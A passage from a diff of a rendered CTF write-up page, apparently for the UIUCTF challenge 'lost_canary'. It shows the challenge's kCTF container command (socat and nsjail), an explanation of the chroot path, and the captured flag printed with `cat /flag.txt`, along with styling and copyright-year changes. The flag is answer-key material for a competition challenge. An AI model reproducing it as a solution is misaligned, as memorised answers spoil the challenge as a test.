-</span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010"></span><span style="color:#66d9ef">CMD</span> kctf_setup <span style="color:#f92672">&amp;&amp;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>   kctf_drop_privs <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>  socat <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>     TCP-LISTEN:1337,reuseaddr,fork <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>     EXEC:<span style="color:#e6db74">&#34;kctf_pow nsjail --config /home/user/nsjail.cfg -- /home/user/lost_canary&#34;</span><span style="color:#960050;background-color:#1e0010">
+</span></span></span><span style="display:flex;"><span><span style="color:#66d9ef">CMD</span> kctf_setup <span style="color:#f92672">&amp;&amp;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>   kctf_drop_privs <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  socat <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>     TCP-LISTEN:1337,reuseaddr,fork <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>     EXEC:<span style="color:#e6db74">&#34;kctf_pow nsjail --config /home/user/nsjail.cfg -- /home/user/lost_canary&#34;</span><span style="color:#960050;background-color:#1e0010">
 </span></span></span></code></pre></div><p>The <code>/chroot/</code> at the beginning of the path is consumed by the nsjail of kctf, which effectively sets <code>/chroot/</code> as our root folder (<code>/</code>).</p>
 <p>As a result, we can receive the flag, by using <code>cat</code>:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-shell" data-lang="shell"><span style="display:flex;"><span>$ cat /flag.txt
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-shell" data-lang="shell"><span style="display:flex;"><span>$ cat /flag.txt
 </span></span><span style="display:flex;"><span>uiuctf<span style="color:#f92672">{</span>the_average_sigpwny_transit_experience<span style="color:#f92672">}</span>
 </span></span></code></pre></div>
       </div></div>
@@ -674,7 +671,7 @@ LEGEND: STACK | HEAP | CODE | DATA | RWX | RODATA
   <div class="footer__inner">
     
       <div class="copyright copyright--user">
-        <span>© 2021-2024 CyberTaskForce Zero</span>
+        <span>© 2021-2024, 2026 CyberTaskForce Zero</span>
     
         <span>:: Theme made by <a href="https://twitter.com/panr">panr</a></span>
       </div>
